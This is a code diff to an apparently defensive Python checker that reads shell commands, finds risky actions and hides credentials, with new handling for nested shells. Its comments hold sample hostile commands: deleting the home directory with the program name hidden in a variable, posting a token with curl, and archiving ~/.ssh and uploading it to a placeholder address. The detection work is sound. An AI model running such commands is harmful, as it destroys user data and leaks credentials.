@@ -39,13 +39,13 @@ if __package__:
     from .command_actions import LEVELS, match_actions, match_programs
     from .command_parts import MAX_CHARS, POWERSHELLS, TooComplex, guess_shell, read_command
     from .linear_patterns import Steps
-    from .redaction import credential_values, doubtful_values, hidden_words, hide_words, is_like_a_password, is_particular, named_credentials
+    from .redaction import Script, credential_values, doubtful_values, hidden_words, hide_words, is_like_a_password, is_particular, named_credentials, taken_apart
     from .report_io import safe_console, tool_version
 else:
     from command_actions import LEVELS, match_actions, match_programs
     from command_parts import MAX_CHARS, POWERSHELLS, TooComplex, guess_shell, read_command
     from linear_patterns import Steps
-    from redaction import credential_values, doubtful_values, hidden_words, hide_words, is_like_a_password, is_particular, named_credentials
+    from redaction import Script, credential_values, doubtful_values, hidden_words, hide_words, is_like_a_password, is_particular, named_credentials, taken_apart
     from report_io import safe_console, tool_version
 
 SYSTEMS = ("linux", "macos", "windows")
@@ -355,25 +355,66 @@ def _around_reason(text, says_why, limit=200):
     return next((found for found in (together(needed | addresses), together(needed)) if len(found) <= 2 * limit and says_why(found)), None)
 
 
-def _plain(program, secrets=()):
-    """The words of one program as they were written, or as the shell reads them when the writing hides that: "X=rm; $X -rf ~"."""
-    written, *words = (re.sub("[\"'\\\\^`]", "", text) for text in (program.raw, *program.words))
-    if all(part in written for word in words for part in word.split()):
-        return tuple(program.written)
+def _without_quotes(text):
+    return re.sub("[\"'\\\\^`]", "", text)
+
+
+def _written(program):
+    """The words of a program as they stand in the command, also of one that another one starts: sudo X 'a b'."""
+    if program.begin >= 0 or program.source or program.parent is None:
+        return program.written
+    around, words = _written(program.parent), program.words
+    plain = [taken_apart(word.strip(), program.parent.shell)[0] for word in around]
+    for first in range(len(around) - len(words), 0, -1):
+        if plain[first:first + len(words)] == words:
+            return [around[first].lstrip(), *around[first + 1:first + len(words)]]
+    return program.written
+
+
+def _plain(program, secrets=(), scripts=None):
+    """The words of one program as they were written, or as the shell reads them when the writing hides that: "X=rm; $X -rf ~". In parts, see _cut()."""
+    written = _written(program)
+    plain, *words = map(_without_quotes, ("".join(written), *program.words))
+    if all(part in plain for word in words for part in word.split()):
+        return _cut(written, program, scripts)
     words, first = program.understood, len(program.env) + 1  # the name of the program stays
+    quoted = {taken_apart(word.strip(), program.shell)[0]: word.strip() for word in written}
+    words[first:first + len(program.words) - 1] = [" " + quoted[word] if word in quoted else shown for word, shown in zip(program.words[1:], words[first:])]
     if not secrets:
-        return tuple(words)
+        return _cut(words, program, scripts)
     others = hide_words(words[first:], secrets)  # X_TOKEN=abc; curl -d $X_TOKEN
     together = hide_words("".join(words[first:]), secrets)
-    return (*words[:first], *others) if together == "".join(others) else "".join(words[:first]) + together
+    return _cut((*words[:first], *others), program, scripts) if together == "".join(others) else ("".join(words[:first]) + together,)
 
 
-def _in_parts(command, programs):
-    """The command, cut where a program begins or ends, and each program cut into its words."""
+def _scripts(programs):
+    """{program: {text: the shell that reads it}} for the programs that start others: sh -c "..."."""
+    found = {}
+    for program in programs:
+        if program.parent is not None and program.source.strip():
+            found.setdefault(id(program.parent), {})[program.source.strip()] = program.shell
+    return found
+
+
+def _cut(words, program, scripts):
+    """[words, script, words, ...]: a word that another shell reads as a command is a part of its own."""
+    parts, inside = [[]], (scripts or {}).get(id(program), {})
+    for word in words:
+        text = taken_apart(word, program.shell)[0] if inside and re.search(r"\S\s", word) else ""
+        shell = next((shell for script, shell in inside.items() if script in text), "") if text else ""
+        if shell:
+            parts += [Script(word, shell), []]
+        else:
+            parts[-1].append(word)
+    return tuple(part if isinstance(part, str) else tuple(part) for part in parts if part)
+
+
+def _in_parts(command, programs, scripts=None):
+    """The command, cut where a program begins or ends, and each program cut into its words. ``programs`` are those that were read in it."""
     parts, place = [], 0
     for program in sorted(programs, key=lambda program: (program.begin, -len(program.raw))):
-        if program.parent is None and program.raw and program.begin >= place and command.startswith(program.raw, program.begin):
-            parts += [command[place:program.begin], tuple(program.written)]
+        if program.raw and program.begin >= place and command.startswith(program.raw, program.begin):
+            parts += [command[place:program.begin], *_cut(program.written, program, scripts)]
             place = program.begin + len(program.raw)
     return (*parts, command[place:])
 
@@ -398,10 +439,10 @@ def _as_written(program, programs, secrets=()):
         program = program.parent
     while end + 1 < len(level) and _brackets(level[end], level[end + 1]):
         end += 1
-    between = [_brackets(*pair, "()|") for pair in zip(level[start:end], level[start + 1:end + 1])]
-    parts = [_plain(level[start], secrets)]
+    between, scripts = [_brackets(*pair, "()|") for pair in zip(level[start:end], level[start + 1:end + 1])], _scripts(programs)
+    parts = [*_plain(level[start], secrets, scripts)]
     for text, other in zip(between, level[start + 1:end + 1]):
-        parts += [text or " | ", _plain(other, secrets)]
+        parts += [text or " | ", *_plain(other, secrets, scripts)]
     if any(between):  # the first and the last bracket stand outside
         first, last, open_ones = level[start], level[end], sum(text.count("(") - text.count(")") for text in map("".join, parts))
         head, tail = first.source[max(first.begin - 40, 0):first.begin], last.source[last.begin + len(last.raw):][:40]
@@ -429,7 +470,8 @@ def check_command(command, system=None, shell=None):
         programs = list(error.programs[:100])
         findings.append({**_UNREADABLE, "detail": f"{str(error).capitalize()}. Ask for a simpler form.",
                          "source": "prompt-injection-auditor", "hidden": False})
-    whole = _in_parts(command, programs)
+    scripts = _scripts(programs)
+    whole = _in_parts(command, [program for program in programs if program.parent is None], scripts)
     secrets = frozenset(named_credentials(set().union(*({id(program.values): program.values.items() for program in programs}.values()))))
     known = frozenset(credential_values(whole, shell).union(filter(is_particular, secrets)))
     hide, cut = (functools.lru_cache(maxsize=None)(function) for function in (hidden_words, _shown))
@@ -497,7 +539,8 @@ def check_command(command, system=None, shell=None):
         while outer and len(found) == 1 and not says_why(words):
             # It takes more than this program: "tar cf a ~/.ssh; curl -T a ADDRESS", "sudo echo > /var/log/x", "bash -c '...'".
             reader = outer.shell if outer.parent else shell
-            reads, together = functools.partial(says_why, reader=reader), hide((outer.source,) if outer.parent else whole, known, shell=reader)
+            around = _in_parts(outer.source, [other for other in programs if other.source is outer.source], scripts) if outer.parent else whole
+            reads, together = functools.partial(says_why, reader=reader), hide(around, known, shell=reader)
             if reads(together):
                 found.append(brief(together, reads))
                 reason = found[1][2]
